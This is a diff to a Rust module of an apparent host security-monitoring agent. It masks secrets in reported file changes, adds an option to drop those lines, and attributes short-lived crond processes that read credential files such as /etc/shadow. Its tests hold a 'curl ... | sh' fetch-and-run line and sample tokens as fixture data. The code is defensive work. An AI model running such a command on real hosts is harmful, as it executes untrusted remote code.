@@ -28,11 +28,13 @@ mod traces;
 mod web;
 
 use super::fim::Fim;
+use super::kevents;
+use super::mask;
 use super::procs::{self, Captured};
 use super::rule_active;
-use crate::config::Config;
+use crate::config::{Config, ShowChanges};
 use crate::packages::Packages;
-use crate::state::State;
+use crate::state::{plain, State};
 use serde::{Deserialize, Serialize};
 use std::collections::{BTreeSet, HashMap, HashSet, VecDeque};
 use std::path::{Path, PathBuf};
@@ -272,9 +274,25 @@ fn shown(cmdline: &str) -> String {
     out.join(" ")
 }
 
+/// New lines of a file, for `Finding::changed_lines`: without secrets, and for
+/// the server alone.
+fn new_lines<'a>(lines: impl Iterator<Item = &'a str>, style: mask::Style) -> String {
+    let line = |l: &String| format!("+ {}", plain(&l.replace('\t', " "), 200));
+    let lines: Vec<String> = mask::lines(lines, style).iter().map(line).collect();
+    lines.join("\n")
+}
+
+/// `watch.show_changes = "off"`: no lines of files at all.
+fn without_lines(cfg: &Config, mut f: Finding) -> Finding {
+    if cfg.watch.show_changes == ShowChanges::Off {
+        f.changed_lines.clear();
+    }
+    f
+}
+
 /// What goes out with a finding, without the passwords in it.
 fn tidy(mut f: Finding) -> Finding {
-    const COMMANDS: &[&str] = &["started_by", "command", "commands", "ancestors", "lines"];
+    const COMMANDS: &[&str] = &["started_by", "command", "commands", "ancestors"];
     for (k, v) in &mut f.evidence {
         if k.ends_with("cmdline") || COMMANDS.contains(&k.as_str()) {
             let lines = v.split('\n').map(shown);
@@ -616,7 +634,7 @@ impl Extended {
             }
         }
         self.programs.note_written(written);
-        for (mut o, above) in opened {
+        for (mut o, mut above) in opened {
             if o.by.exe.is_empty() {
                 o.by.exe = files::program_of(o.by.pid);
                 o.by.name = crate::util::basename(&o.by.exe).to_string();
@@ -627,6 +645,12 @@ impl Extended {
                 .find(|c| c.p.pid == o.by.pid && (o.by.start == 0 || c.p.start == o.by.start));
             if let Some(c) = start {
                 o.by = secrets::together(&o.by, &c.p);
+            } else if above.is_some() && o.by.exe.is_empty() && o.by.name.is_empty() {
+                // (Only the second time: a start is not always heard of first.)
+                if let Some(p) = still_its_parent(o.by.pid, kevents::forked_from, all, started) {
+                    o.by = p;
+                    above = None;
+                }
             }
             self.secrets.note(o, |by| match start {
                 Some(c) if !c.ancestors.is_empty() => c.ancestors.clone(),
@@ -679,7 +703,9 @@ impl Extended {
                 crate::warn!("written files and credential reads: there were more than could be looked at, some were missed (at least {} reports)", lost);
             }
         }
-        out.into_iter().map(tidy).collect()
+        out.into_iter()
+            .map(|f| without_lines(cfg, tidy(f)))
+            .collect()
     }
 
     /// Files that run something by themselves, on top of what the integrity
@@ -693,7 +719,9 @@ impl Extended {
         let mut out = self.startup.system(root, &places, &mut memory.startup);
         out.extend(self.startup.package_scripts(root));
         memory.changed |= std::mem::take(&mut self.startup.changed);
-        out.into_iter().map(tidy).collect()
+        out.into_iter()
+            .map(|f| without_lines(cfg, tidy(f)))
+            .collect()
     }
 
     /// Is it time to look at all files again?
@@ -748,7 +776,9 @@ impl Extended {
         if active(traces::CONFIG_RULE) {
             out.extend(self.config.scan(memory));
         }
-        out.into_iter().map(tidy).collect()
+        out.into_iter()
+            .map(|f| without_lines(cfg, tidy(f)))
+            .collect()
     }
 
     /// Look at many files.
@@ -980,6 +1010,31 @@ fn startup_rules(cfg: &Config) -> startup::On {
     }
 }
 
+/// What a process was that is gone and ran no program of its own: the same as
+/// the one that started it. For every job, crond starts a process that looks
+/// up the account, and with a short job that is over in no time.
+fn still_its_parent(
+    pid: u32,
+    forked_from: impl Fn(u32) -> Option<u32>,
+    all: &[ProcInfo],
+    started: &[Captured],
+) -> Option<ProcInfo> {
+    let mut at = pid;
+    for _ in 0..4 {
+        at = forked_from(at)?;
+        let of_starts = || started.iter().map(|c| &c.p).rfind(|p| p.pid == at);
+        if let Some(p) = all.iter().find(|p| p.pid == at).or_else(of_starts) {
+            return Some(ProcInfo {
+                pid,
+                ppid: at,
+                start: 0,
+                ..p.clone()
+            });
+        }
+    }
+    None
+}
+
 fn ancestors(p: &ProcInfo, all: &[ProcInfo]) -> Vec<ProcInfo> {
     let up = |pid: u32| all.iter().find(|q| q.pid == pid);
     std::iter::successors(up(p.ppid), |q| up(q.ppid).filter(|n| n.pid != q.pid))
@@ -1166,11 +1221,63 @@ mod tests {
             assert_eq!(shown(cmd), want);
         }
         let f = Finding::new(hooks::RULE, tripvex_common::Severity::Low, "x")
-            .ev("lines", "export PATH=/x\nexport API_TOKEN=abc")
+            .ev("commands", "export PATH=/x\nexport API_TOKEN=abc")
             .ev("sender_cmdline", "mysqldump -psecret db");
         let f = tidy(f).evidence;
-        assert_eq!(f["lines"], "export PATH=/x\nexport API_TOKEN=***");
+        assert_eq!(f["commands"], "export PATH=/x\nexport API_TOKEN=***");
         assert_eq!(f["sender_cmdline"], "mysqldump -p*** db");
+    }
+
+    #[test]
+    fn lines_of_files_go_out_without_secrets_or_not_at_all() {
+        let l = [
+            "export API_TOKEN=abcdef123",
+            "curl\thttp://example.com/x | sh",
+        ];
+        let mut f = Finding::new(hooks::RULE, tripvex_common::Severity::Low, "x");
+        f.changed_lines = new_lines(l.into_iter(), mask::Style::Shell);
+        assert_eq!(
+            f.changed_lines,
+            "+ export API_TOKEN=[hidden]\n+ curl http://example.com/x | sh"
+        );
+        let mut cfg = Config::default();
+        assert!(!without_lines(&cfg, f.clone()).changed_lines.is_empty());
+        cfg.watch.show_changes = ShowChanges::Off;
+        assert_eq!(without_lines(&cfg, f).changed_lines, "");
+    }
+
+    /// crond looks up the account in a process that starts no program itself.
+    #[test]
+    fn a_process_that_ran_nothing_of_its_own() {
+        let p = |pid: u32, exe: &str| ProcInfo {
+            pid,
+            ppid: 1,
+            start: 5,
+            exe: exe.into(),
+            name: crate::util::basename(exe).into(),
+            ..Default::default()
+        };
+        let all = [p(1, "/usr/lib/systemd/systemd"), p(40, "/usr/sbin/crond")];
+        let from = |pid: u32| match pid {
+            50 => Some(40),
+            51 => Some(50),
+            60 => Some(61),
+            61 => Some(60),
+            _ => None,
+        };
+        let is = still_its_parent(50, from, &all, &[]).unwrap();
+        assert_eq!((is.pid, is.ppid, is.start), (50, 40, 0));
+        let hashes = secrets::Watched {
+            path: "/etc/shadow".into(),
+            real: "/etc/shadow".into(),
+            id: (1, 1),
+            kind: "hashes",
+        };
+        assert!(secrets::meant_for(&is, &hashes));
+        let is = still_its_parent(51, from, &all, &[]).unwrap();
+        assert_eq!((is.exe.as_str(), is.ppid), ("/usr/sbin/crond", 40));
+        assert!(still_its_parent(60, from, &all, &[]).is_none());
+        assert!(still_its_parent(70, from, &all, &[]).is_none());
     }
 
     #[test]
